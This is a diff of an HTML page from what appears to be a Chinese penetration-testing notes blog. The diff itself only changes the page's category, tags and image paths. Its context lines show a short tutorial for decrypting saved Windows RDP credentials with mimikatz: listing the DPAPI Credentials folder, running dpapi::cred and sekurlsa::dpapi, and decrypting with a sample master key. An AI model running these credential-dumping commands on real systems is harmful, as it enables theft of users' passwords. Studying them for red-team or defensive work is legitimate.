@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,mstsc," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -256,23 +256,23 @@
 </ol>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">dir /a %userprofile%\AppData\Local\Microsoft\Credentials\*</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/082/image-20210618083037000.jpg" alt="image-20210618083037000"></p>
+<p><img src="/images/notes/080/image-20210618083037000.jpg" alt="image-20210618083037000"></p>
 <p>得到值<br>2. 运行mimikatz</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Privilege::debug</span><br><span class="line"></span><br><span class="line">dpapi::cred /in:C:\Users\Administrator\AppData\Local\Microsoft\Credentials\089D8747554023983CD7782D6CF220F8 </span><br><span class="line">#089D8747554023983CD7782D6CF220F8 是从第一步得到的值</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/082/image-20210618083037001.png" alt="image-20210618083037001"></p>
+<p><img src="/images/notes/080/image-20210618083037001.png" alt="image-20210618083037001"></p>
 <p>从结果中找到guidMasterKey，获取guidMasterKey的值</p>
-<p><img src="/images/notes/082/image-20210618083037002.jpg" alt="image-20210618083037002"></p>
+<p><img src="/images/notes/080/image-20210618083037002.jpg" alt="image-20210618083037002"></p>
 <ol start="3">
 <li></li>
 </ol>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">#mimikatz执行</span><br><span class="line">sekurlsa::dpapi</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/082/image-20210618083037003.jpg" alt="image-20210618083037003"></p>
+<p><img src="/images/notes/080/image-20210618083037003.jpg" alt="image-20210618083037003"></p>
 <p>找到记录下来guidMasterKey值对应的MasterKey 值<br>4.解密凭证</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">dpapi::cred /in:C:\Users\Administrator\AppData\Local\Microsoft\Credentials\089D8747554023983CD7782D6CF220F8 /masterkey:2f27aaf7251e3e5be3007e1c1590b49b0ccfb099661b9c5b586de596247f0d428e231d04613e5d3ccec1622c8f1ccef1529321eab2f19e889004edb431470486</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/082/image-20210618083037004.jpg" alt="image-20210618083037004"></p>
+<p><img src="/images/notes/080/image-20210618083037004.jpg" alt="image-20210618083037004"></p>
 
     </div>
   </div>
@@ -315,12 +315,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/mstsc/">
-              #mstsc
             </a>
           </span>
           
